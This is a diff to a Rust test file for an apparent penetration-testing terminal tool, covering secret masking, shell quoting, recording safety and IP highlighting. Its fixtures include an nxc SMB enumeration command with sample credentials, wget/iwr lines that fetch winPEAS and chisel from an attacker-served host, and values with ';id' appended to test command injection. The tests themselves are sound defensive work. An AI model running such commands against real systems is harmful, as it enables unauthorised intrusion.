@@ -5,15 +5,15 @@ use std::path::PathBuf;
 use chrono::Local;
 use tempfile::TempDir;
 
-use pwn_term::broker::model::{ScanStatus, ServeStatus};
+use pwn_term::broker::model::{shell_single_quote, CredInfo, ScanStatus, ServeStatus, ServedFile};
 use pwn_term::broker::paths::BrokerPaths;
 use pwn_term::broker::playbooks::{build_auto_vars, fill_placeholders};
-use pwn_term::broker::read_snapshot;
+use pwn_term::broker::{read_snapshot, BrokerWatcher};
 use pwn_term::config::{CustomHighlightRule, HighlightConfig, RecordConfig};
 use pwn_term::highlight::rules::RuleKind;
 use pwn_term::highlight::SemanticHighlighter;
 use pwn_term::record::cast::CastWriter;
-use pwn_term::record::casttext::write_text_copy;
+use pwn_term::record::casttext::{render_text_copy, write_text_copy};
 use pwn_term::record::RecorderTap;
 use pwn_term::terminal::backend::SessionBackend;
 use pwn_term::terminal::layout::{SplitDir, Tab};
@@ -162,20 +162,27 @@ fn end_to_end_broker_palette_and_playbook_autofill() {
 
     // 2. Playbook auto-fill populates TargetIP/User/Pass/Domain and flags <ShareName>
     let pb = &snap.playbooks[0];
-    let vars = build_auto_vars(&snap, snap.current_target(), snap.creds.first(), 4444);
+    let vars = build_auto_vars(&snap, snap.current_target(), snap.creds.first(), 4444, true);
+    let masked_vars = build_auto_vars(&snap, snap.current_target(), snap.creds.first(), 4444, false);
     let (filled1, rem1) = fill_placeholders(&pb.commands[0].command, &vars);
     assert_eq!(filled1, "nxc smb 10.10.10.161 -u 'svc-alfresco' -p 's3rvice' --shares");
     assert!(rem1.is_empty());
 
     let (filled2, rem2) = fill_placeholders(&pb.commands[1].command, &vars);
+    let (masked2, _) = fill_placeholders(&pb.commands[1].command, &masked_vars);
+    assert!(!masked2.contains("s3rvice"));
     assert_eq!(rem2, vec!["<ShareName>".to_string()]);
     let mut prompt = PlaceholderPrompt {
         template: filled2,
+        display_template: masked2,
         pending: rem2,
         index: 0,
         values: std::collections::BTreeMap::new(),
         current_input: "SYSVOL".into(),
     };
+    // Prompt preview must keep the secret masked while commit yields the real command.
+    assert!(!prompt.preview().contains("s3rvice"));
+    assert!(prompt.preview().contains("SYSVOL"));
     let final_cmd = prompt.commit_current().unwrap();
     assert_eq!(
         final_cmd,
@@ -366,7 +373,25 @@ fn headless_split_terminal_renders_pentest_semantic_highlights() {
         port: 8000,
         base_url: "http://10.10.14.23:8000".into(),
         upload_url_template: "http://10.10.14.23:8000/aB9kQ2/<filename>".into(),
-        offered: Vec::new(),
+        offered: vec![
+            ServedFile {
+                url_path: "/winpeas.exe".into(),
+                full_url: "http://10.10.14.23:8000/aB9kQ2/winpeas.exe".into(),
+                filename: "winpeas.exe".into(),
+                linux_cmd: "wget http://10.10.14.23:8000/aB9kQ2/winpeas.exe".into(),
+                windows_cmd: "iwr http://10.10.14.23:8000/aB9kQ2/winpeas.exe -OutFile winpeas.exe"
+                    .into(),
+            },
+            ServedFile {
+                url_path: "/chisel/chisel.exe".into(),
+                full_url: "http://10.10.14.23:8000/aB9kQ2/chisel/chisel.exe".into(),
+                filename: "chisel.exe".into(),
+                linux_cmd: "wget http://10.10.14.23:8000/aB9kQ2/chisel/chisel.exe".into(),
+                windows_cmd:
+                    "iwr http://10.10.14.23:8000/aB9kQ2/chisel/chisel.exe -OutFile chisel.exe"
+                        .into(),
+            },
+        ],
     });
 
     let left_output = concat!(
@@ -413,7 +438,7 @@ fn headless_split_terminal_renders_pentest_semantic_highlights() {
             cd_posix: None,
         },
         Some("dc01".into()),
-        68,
+        66,
         34,
         left_output.as_bytes(),
     );
@@ -542,4 +567,251 @@ fn headless_split_terminal_renders_pentest_semantic_highlights() {
         }
         fs::write(ppm_path, ppm).unwrap();
     }
+}
+
+#[test]
+fn security_quoting_masking_and_json_redaction() {
+    // Shell quoting handles apostrophes and control chars cleanly.
+    assert_eq!(shell_single_quote("O'Brien"), "'O'\"'\"'Brien'");
+    assert!(!shell_single_quote("ok\n;id").contains('\n'));
+
+    // Impacket spec quotes accounts with spaces/apostrophes and targets safely.
+    let cred = CredInfo {
+        n: 1,
+        username: "O'Brien".into(),
+        domain: "corp.local".into(),
+        secret: "p'ss;id".into(),
+        kind: "password".into(),
+        found_on: "dc01".into(),
+        works_on: vec![],
+        note: String::new(),
+    };
+    let spec = cred.impacket_spec("10.10.10.161;id");
+    assert!(spec.starts_with('\''));
+    assert!(spec.contains("O'\"'\"'Brien"));
+    assert!(spec.contains("10.10.10.161;id"));
+
+    // Context-aware playbook substitution escapes single quotes inside single-quoted args.
+    let mut vars = std::collections::BTreeMap::new();
+    vars.insert("<Pass>".into(), "p'ss".into());
+    vars.insert("<User>".into(), "a\"b$c".into());
+    let (filled, rem) = fill_placeholders("nxc smb 10.10.10.161 -u \"<User>\" -p '<Pass>'", &vars);
+    assert!(rem.is_empty());
+    assert_eq!(
+        filled,
+        "nxc smb 10.10.10.161 -u \"a\\\"b\\$c\" -p 'p'\\''ss'"
+    );
+
+    // Masked playbook palette must not leak secret in title or preview when reveal_secrets=false.
+    let (_tmp, paths) = build_fixture();
+    let mut snap = read_snapshot(&paths, None, false, 1);
+    snap.serve = Some(ServeStatus {
+        pid: 99,
+        box_id: "box-forest-1".into(),
+        box_name: "forest".into(),
+        target: "dc01".into(),
+        folder_posix: "/tmp/upload".into(),
+        secret: "TOPSECRET99".into(),
+        address: "10.10.14.23".into(),
+        port: 8000,
+        base_url: "http://10.10.14.23:8000".into(),
+        upload_url_template: "http://10.10.14.23:8000/TOPSECRET99/<filename>".into(),
+        offered: vec![ServedFile {
+            url_path: "/winpeas.exe".into(),
+            full_url: "http://10.10.14.23:8000/TOPSECRET99/winpeas.exe".into(),
+            filename: "winpeas.exe".into(),
+            linux_cmd: "wget http://10.10.14.23:8000/TOPSECRET99/winpeas.exe".into(),
+            windows_cmd: "iwr http://10.10.14.23:8000/TOPSECRET99/winpeas.exe -OutFile winpeas.exe"
+                .into(),
+        }],
+    });
+
+    let mut pal = CommandPalette::default();
+    pal.open_with(PaletteCategory::Playbooks, &snap, snap.current_target(), false, true, 4444);
+    pal.active_playbook = Some("02-enum/smb".into());
+    pal.query.clear();
+    pal.rebuild(&snap, snap.current_target(), false, true, 4444);
+    assert!(!pal.items.is_empty());
+    for item in &pal.items {
+        assert!(!item.title.contains("s3rvice"), "leaked password in title: {}", item.title);
+        assert!(!item.preview.contains("s3rvice"), "leaked password in preview: {}", item.preview);
+    }
+
+    // Serve palette must mask upload secret when reveal_secrets=false.
+    pal.open_with(PaletteCategory::Serve, &snap, snap.current_target(), false, true, 4444);
+    for item in &pal.items {
+        assert!(!item.subtitle.contains("TOPSECRET99"));
+        assert!(!item.preview.contains("TOPSECRET99"));
+    }
+
+    // JSON snapshot serialization must never emit credential or serve secrets.
+    let json = serde_json::to_string(&snap).unwrap();
+    assert!(!json.contains("s3rvice"));
+    assert!(!json.contains("31d6cfe0d16ae931b73c59d7e0c089c0"));
+    assert!(!json.contains("TOPSECRET99"));
+}
+
+#[test]
+fn recording_rejects_traversal_and_never_overwrites_concurrent_casts() {
+    let (_tmp, paths) = build_fixture();
+    let snap = read_snapshot(&paths, None, false, 1);
+    let cfg = RecordConfig {
+        auto_render_text: false,
+        write_broker_marker: false,
+        fallback_dir: None,
+    };
+
+    let tap = RecorderTap::new();
+    let err = tap
+        .start(1, Some("../sibling"), 80, 24, None, &snap, &paths, &cfg, None)
+        .unwrap_err();
+    assert!(err.contains("invalid") || err.contains("disallowed"));
+
+    // Two concurrent recordings started within the same second must produce distinct cast files.
+    let tap1 = RecorderTap::new();
+    let tap2 = RecorderTap::new();
+    let (_, path1) = tap1
+        .start(1, Some("dc01"), 80, 24, None, &snap, &paths, &cfg, None)
+        .unwrap();
+    let (_, path2) = tap2
+        .start(2, Some("dc01"), 80, 24, None, &snap, &paths, &cfg, None)
+        .unwrap();
+    assert_ne!(path1, path2);
+    tap1.on_output(b"first-session\r\n");
+    tap2.on_output(b"second-session\r\n");
+    tap1.stop().unwrap();
+    tap2.stop().unwrap();
+    assert!(fs::read_to_string(&path1).unwrap().contains("first-session"));
+    assert!(fs::read_to_string(&path2).unwrap().contains("second-session"));
+}
+
+#[test]
+fn casttext_preserves_text_across_narrowing_resize_and_bounds_scroll() {
+    let tmp = TempDir::new().unwrap();
+    let cast = tmp.path().join("resize.cast");
+    fs::write(
+        &cast,
+        concat!(
+            "{\"version\":3,\"term\":{\"cols\":10,\"rows\":4},\"timestamp\":1776400000,\"title\":\"t\"}\n",
+            "[0.01,\"o\",\"abcdefghij\"]\n",
+            "[0.02,\"r\",\"5x4\"]\n",
+            "[0.03,\"o\",\"\\u001b[9999999Sdone\\r\\n\"]\n",
+        ),
+    )
+    .unwrap();
+    let rendered = render_text_copy(&cast, "box", "id", "dc01").unwrap();
+    assert!(
+        rendered.contains("abcdefghij"),
+        "expected full pre-resize line to survive narrowing resize, got:\n{rendered}"
+    );
+    assert!(rendered.contains("done"));
+}
+
+#[test]
+fn broker_watcher_detects_in_place_target_ip_update() {
+    let (_tmp, paths) = build_fixture();
+    let watcher = BrokerWatcher::start(paths.clone(), 80, None, false, None);
+    let snap1 = watcher.refresh_now();
+    assert_eq!(snap1.current_target().unwrap().ips, vec!["10.10.10.161"]);
+
+    // Update target IP in place without changing target count.
+    let target_toml = paths
+        .home
+        .join("active")
+        .join("2026-12-17_htb_forest")
+        .join("targets")
+        .join("dc01")
+        .join("target.toml");
+    let updated = fs::read_to_string(&target_toml)
+        .unwrap()
+        .replace("10.10.10.161", "10.10.10.199");
+    fs::write(&target_toml, updated).unwrap();
+
+    // Wait briefly for the watcher poll loop to pick up the change automatically.
+    let mut saw_update = false;
+    for _ in 0..20 {
+        std::thread::sleep(std::time::Duration::from_millis(50));
+        if watcher
+            .snapshot()
+            .current_target()
+            .is_some_and(|t| t.ips == vec!["10.10.10.199"])
+        {
+            saw_update = true;
+            break;
+        }
+    }
+    assert!(saw_update, "BrokerWatcher failed to publish in-place IP update");
+}
+
+#[test]
+fn renderer_preserves_combining_marks_and_highlights_ipv6_and_adjacent_ipv4() {
+    // 1. Combining acute accent (`e` + U+0301) must render visibly distinct from bare `e`.
+    let w = 240u32;
+    let h = 120u32;
+    let palette = ThemeKind::CycloramaDawn.palette();
+    let mut fonts = FontAtlas::new(None);
+    let metrics = fonts.cell_metrics(16.0, 1.25);
+    let snap = pwn_term::broker::model::BrokerSnapshot::default();
+    let mut hl = SemanticHighlighter::new(HighlightConfig::default(), None);
+    let modal = CommandPalette::default();
+
+    let render_text = |bytes: &[u8], fonts: &mut FontAtlas, hl: &mut SemanticHighlighter| -> Vec<u32> {
+        let pane = Pane::new_headless(
+            1,
+            SessionBackend::Local {
+                shell: None,
+                cwd: None,
+            },
+            None,
+            20,
+            4,
+            bytes,
+        );
+        let tab = Tab::new(1, 1);
+        let mut panes = HashMap::new();
+        panes.insert(1, pane);
+        let mut buf = vec![0u32; (w * h) as usize];
+        render_frame(
+            &mut buf,
+            w,
+            h,
+            &palette,
+            fonts,
+            metrics,
+            &[tab],
+            0,
+            &panes,
+            &snap,
+            hl,
+            &modal,
+            &SearchState::default(),
+            None,
+            false,
+            4,
+        );
+        buf
+    };
+
+    let plain_buf = render_text(b"cafe\r\n", &mut fonts, &mut hl);
+    let accent_buf = render_text("cafe\u{0301}\r\n".as_bytes(), &mut fonts, &mut hl);
+    assert_ne!(
+        plain_buf, accent_buf,
+        "combining acute accent must render visibly distinct pixels"
+    );
+
+    // 2. Adjacent IPv4s, compressed IPv6, and bracketed IPv6 URLs all highlight accurately.
+    let line = "10.10.10.1 10.10.10.2 ::1 2001:db8::1 http://[2001:db8::1]:8080/wsman";
+    let map: Vec<(usize, usize)> = line
+        .char_indices()
+        .enumerate()
+        .map(|(col, (b, _))| (b, col))
+        .collect();
+    let spans = hl.scan_row(line, &map, &palette);
+    assert!(spans.iter().any(|s| s.kind == RuleKind::IpAddress && s.matched_text == "10.10.10.1"));
+    assert!(spans.iter().any(|s| s.kind == RuleKind::IpAddress && s.matched_text == "10.10.10.2"));
+    assert!(spans.iter().any(|s| s.kind == RuleKind::IpAddress && s.matched_text == "::1"));
+    assert!(spans.iter().any(|s| s.kind == RuleKind::IpAddress && s.matched_text == "2001:db8::1"));
+    assert!(spans
+        .iter()
+        .any(|s| s.kind == RuleKind::Url && s.matched_text == "http://[2001:db8::1]:8080/wsman"));
 }
